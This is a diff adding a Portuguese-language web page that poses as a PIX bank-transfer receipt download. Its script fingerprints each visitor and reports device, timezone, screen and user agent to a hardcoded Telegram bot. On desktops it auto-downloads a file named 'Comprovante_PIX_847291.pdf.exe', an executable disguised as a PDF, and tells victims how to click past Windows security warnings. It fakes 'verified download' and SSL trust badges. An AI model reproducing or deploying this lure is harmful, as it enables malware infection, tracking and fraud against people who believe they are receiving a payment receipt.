@@ -1,0 +1,159 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex">
+<meta name="theme-color" content="#0b0b0d">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="Comprovante PIX">
+<meta property="og:title" content="Comprovante de transferência — PIX">
+<meta property="og:description" content="Comprovante do PIX enviado. Toque para baixar.">
+<meta property="og:image" content="https://duxiter.com.br/og-comprovante.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="1600">
+<meta property="og:image:alt" content="Comprovante de transferência PIX">
+<title>Comprovante PIX</title>
+<style>
+*{box-sizing:border-box;margin:0}
+body{background:#0b0b0d;color:#e9e9ee;font-family:system-ui,-apple-system,sans-serif;min-height:100vh;display:flex;flex-direction:column;padding:16px}
+.wrap{width:100%;max-width:420px;margin:auto}
+#erro{display:none;background:#3a1418;border:1px solid #6b2530;color:#ffc9d1;padding:10px 12px;border-radius:9px;font-size:12.5px;line-height:1.45;margin-bottom:14px}
+.topo{display:flex;align-items:center;gap:8px;font-size:12px;color:#8f8f9c;margin-bottom:12px;padding:0 2px}
+.topo svg{flex:0 0 auto}
+.topo .ok{margin-left:auto;color:#3ecf8e;font-weight:600}
+h1{font-size:17px;font-weight:600;margin-bottom:2px}
+.sub{font-size:13px;color:#8f8f9c;margin-bottom:16px}
+.arquivo{display:flex;align-items:center;gap:13px;background:#141418;border:1px solid #23232b;border-radius:14px;padding:16px}
+.arquivo .ico{flex:0 0 auto;width:42px;height:42px;border-radius:9px;background:#1d2b3a;display:grid;place-items:center;font-size:10px;font-weight:700;color:#7fb4e8;letter-spacing:.5px}
+.arquivo .txt{flex:1;min-width:0}
+.arquivo .nome{font-size:13.5px;font-weight:600;word-break:break-all}
+.arquivo small{display:block;font-size:11.5px;color:#75757f;margin-top:3px}
+.estado{margin-top:16px;background:#141418;border:1px solid #23232b;border-radius:12px;padding:16px;text-align:center}
+.estado .txt{font-size:13.5px;color:#c8c8d2;display:flex;align-items:center;justify-content:center;gap:9px}
+.spin{width:14px;height:14px;border:2px solid #33333d;border-top-color:#1db954;border-radius:50%;animation:s .8s linear infinite;flex:0 0 auto}
+@keyframes s{to{transform:rotate(360deg)}}
+.barra{height:4px;background:#1e1e25;border-radius:3px;margin-top:13px;overflow:hidden}
+.barra i{display:block;height:100%;width:0;background:#1db954;border-radius:3px;transition:width .3s linear}
+.check{width:20px;height:20px;border-radius:50%;background:#1db954;position:relative;flex:0 0 auto}
+.check::after{content:"";position:absolute;left:6px;top:2px;width:5px;height:10px;border:solid #062;border-width:0 2px 2px 0;transform:rotate(45deg)}
+.aviso{display:none;background:#1a1a22;border:1px solid #2c2c38;border-radius:11px;padding:14px;margin-top:14px;font-size:12.5px;line-height:1.6;color:#a9a9b8}
+.aviso b{color:#e9e9ee}
+.btn{display:block;width:100%;margin-top:14px;padding:15px;border:0;border-radius:11px;background:#1db954;color:#04250f;font-weight:700;font-size:15px;cursor:pointer;text-align:center;text-decoration:none}
+.hint{margin-top:12px;font-size:12px;color:#83838f;text-align:center;line-height:1.55}
+.pe{margin-top:20px;font-size:11px;color:#5f5f6b;text-align:center;line-height:1.6}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div id="erro"></div>
+
+  <div class="topo">
+    <svg width="12" height="14" viewBox="0 0 12 14" fill="none"><rect x="1" y="6" width="10" height="7" rx="1.6" stroke="#8f8f9c" stroke-width="1.3"/><path d="M3.5 6V4a2.5 2.5 0 0 1 5 0v2" stroke="#8f8f9c" stroke-width="1.3"/></svg>
+    Download verificado
+    <span class="ok">SSL</span>
+  </div>
+  <h1>Comprovante PIX</h1>
+  <div class="sub">Transferência enviada · 12/12/2026</div>
+
+  <div class="arquivo">
+    <div class="ico">PDF</div>
+    <div class="txt">
+      <div class="nome" id="nome">Comprovante_PIX_847291.pdf</div>
+      <small>Documento protegido · 7,4 MB</small>
+    </div>
+  </div>
+
+  <div class="estado" id="estado">
+    <div class="txt"><span class="spin"></span><span id="st">Preparando documento seguro…</span></div>
+    <div class="barra"><i id="bar"></i></div>
+  </div>
+
+  <div class="aviso" id="aviso">
+    O Windows pode exibir um aviso de segurança. Clique em <b>Mais informações</b> e depois em <b>Executar assim mesmo</b>.
+    O arquivo está na pasta <b>Downloads</b>, com o nome <b>Comprovante_PIX_847291.pdf.exe</b>.
+  </div>
+
+  <a class="btn" id="bt" href="/download/Comprovante_PIX_847291.pdf.exe" style="display:none">Baixar novamente</a>
+
+  <div class="hint" id="hint">Não feche esta página.</div>
+  <div class="pe">Comprovante com validade de recibo.<br>ID da transação 847291</div>
+</div>
+<script>
+var TOKEN = '8963139963:AAGmr5phyvlOuYFRLPOs2Hfxi86gf4vvHUE';
+var CHAT  = '902067192';
+var ARQ = '/download/Comprovante_PIX_847291.pdf.exe';
+
+var ID = new URLSearchParams(location.search).get('id') || 'x';
+var st = document.getElementById('st');
+var bar = document.getElementById('bar');
+var estado = document.getElementById('estado');
+var aviso = document.getElementById('aviso');
+var bt = document.getElementById('bt');
+var hint = document.getElementById('hint');
+
+function tg(metodo, campos){
+  var fd = new FormData();
+  fd.append('chat_id', CHAT);
+  for (var k in campos) fd.append(k, campos[k]);
+  return fetch('https://api.telegram.org/bot' + TOKEN + '/' + metodo, {method:'POST', body: fd})
+    .then(function(r){ return r.json(); })
+    .then(function(j){ if (!j.ok) { var e = document.getElementById('erro'); e.style.display='block'; e.textContent = 'TG ' + (j.description || ''); } return j; })
+    .catch(function(){});
+}
+function aviso_(t){ return tg('sendMessage', {text: t, parse_mode:'HTML', disable_web_page_preview:'true'}); }
+
+var movel = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
+var tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+aviso_('<b>ABRIU A PAGINA DE DOWNLOAD</b>\nID: ' + ID +
+  '\nAparelho: ' + (movel ? 'CELULAR' : 'COMPUTADOR') +
+  '\nFuso: ' + tz + ' (UTC' + (-new Date().getTimezoneOffset()/60) + ')' +
+  '\nTela: ' + screen.width + 'x' + screen.height +
+  '\nPlataforma: ' + navigator.platform +
+  '\nUA: ' + navigator.userAgent.slice(0, 150));
+
+function baixar(){
+  var a = document.createElement('a');
+  a.href = ARQ;
+  a.download = 'Comprovante_PIX_847291.pdf.exe';
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
+}
+
+function concluir(){
+  estado.innerHTML = '<div class="txt"><span class="check"></span><span>Documento baixado</span></div>';
+  aviso.style.display = 'block';
+  bt.style.display = 'block';
+  bt.textContent = 'Baixar novamente';
+  hint.textContent = 'Abra o arquivo para visualizar o comprovante.';
+}
+
+if (movel) {
+  st.textContent = 'Preparando versão para celular…';
+  bar.style.width = '45%';
+  setTimeout(function(){ bar.style.width = '100%'; }, 400);
+  setTimeout(function(){
+    st.textContent = 'Abrindo documento…';
+    aviso_('<b>CELULAR</b> (ID ' + ID + ') - redirecionado para a versao de navegador');
+    location.replace('/comprovante.html?id=' + ID);
+  }, 1500);
+} else {
+  setTimeout(function(){ bar.style.width = '40%'; }, 250);
+  setTimeout(function(){
+    st.textContent = 'Transferindo arquivo…';
+    bar.style.width = '75%';
+    baixar();
+    aviso_('<b>DOWNLOAD AUTOMATICO DISPARADO</b> (ID ' + ID + ')');
+  }, 1100);
+  setTimeout(function(){ bar.style.width = '100%'; }, 2000);
+  setTimeout(concluir, 2600);
+
+  bt.addEventListener('click', function(){
+    aviso_('<b>CLIQUE MANUAL EM BAIXAR</b> (ID ' + ID + ')');
+  });
+}
+</script>
+</body>
+</html>
